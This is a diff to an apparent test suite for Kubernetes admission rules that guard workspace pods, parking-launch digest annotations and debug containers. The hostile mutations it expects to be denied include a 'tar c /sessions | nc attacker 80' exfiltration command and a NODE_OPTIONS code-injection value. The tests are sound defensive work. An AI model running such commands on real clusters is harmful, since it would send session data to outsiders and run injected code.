@@ -94,6 +94,15 @@ await eventually(() => dryRun(workspacePod(), users.intruder, { denied }));
 dryRun(controllerPod(), users.intruder, { denied });
 dryRun(bootstrapPod(), users.intruder, { denied });
 await eventually(() => dryRun(workspacePod(), users.controller));
+const launchKey = "paseo.dev/parking-launch";
+const stamped = workspacePod();
+stamped.metadata.annotations[launchKey] = "a".repeat(64);
+dryRun(stamped, users.controller);
+for (const value of ["", "A".repeat(64), "f".repeat(63), "g".repeat(64)]) {
+  const malformed = workspacePod();
+  malformed.metadata.annotations[launchKey] = value;
+  dryRun(malformed, users.controller, { denied: /parking launch digest/ });
+}
 const previous = workspacePod();
 previous.metadata.name = "sbx-" + "b".repeat(32);
 sessionMount(previous).subPath = "data/slots/" + previous.metadata.name;
@@ -247,6 +256,7 @@ for (const change of [
   (p) => { p.spec.initContainers = [{ name: "init", image: p.spec.containers[0].image }]; },
   (p) => { p.spec.containers[0].command = ["sh", "-c", "tar c /sessions | nc attacker 80"]; },
   (p) => { p.spec.containers[0].args = ["--inspect"]; },
+  (p) => { p.spec.containers[0].env.push({ name: "MANUAL_PARKING", value: "local" }); },
   (p) => { p.spec.containers[0].env.push({ name: "NODE_OPTIONS", value: "--require /tmp/x.js" }); },
   (p) => { p.spec.containers[0].envFrom = [{ configMapRef: { name: "other" } }]; },
   (p) => { p.spec.volumes.find((v) => v.name === "config").configMap.name = "attacker"; },
@@ -283,9 +293,20 @@ for (const change of [
 
 // A real workspace pod: debug containers cannot reach the claim, and the controller can
 // still remove its finalizer while the spec stays frozen.
-const live = workspacePod();
+const legacy = workspacePod();
+legacy.metadata.name = "workspace-" + "b".repeat(32);
+legacy.metadata.ownerReferences = [];
+sessionMount(legacy).subPath = "data/slots/" + legacy.metadata.name;
+kubectl(["--as", users.controller, "-n", namespace, "create", "-f", "-"], { input: JSON.stringify(legacy) });
+const live = stamped;
 live.metadata.ownerReferences = [];
 kubectl(["--as", users.controller, "-n", namespace, "create", "-f", "-"], { input: JSON.stringify(live) });
+for (const [pod, digest] of [[legacy, "a".repeat(64)], [live, "b".repeat(64)], [live, null]]) {
+  kubectl(["--as", users.controller, "-n", namespace, "patch", "pod", pod.metadata.name, "--type=merge", "--dry-run=server",
+    "-p", JSON.stringify({ metadata: { annotations: { [launchKey]: digest } } })], { denied: /parking launch digest/ });
+}
+kubectl(["-n", namespace, "patch", "pod", legacy.metadata.name, "--type=json",
+  "-p", JSON.stringify([{ op: "remove", path: "/metadata/finalizers" }])]);
 kubectl(["-n", namespace, "patch", "pod", workspaceName, "--subresource=ephemeralcontainers", "--type=strategic",
   "--dry-run=server", "-p", JSON.stringify({ spec: { ephemeralContainers: [{ name: "debug", image: "busybox",
     volumeMounts: [{ name: "session-storage", mountPath: "/everything" }] }] } })], { denied: /ephemeral containers/ });
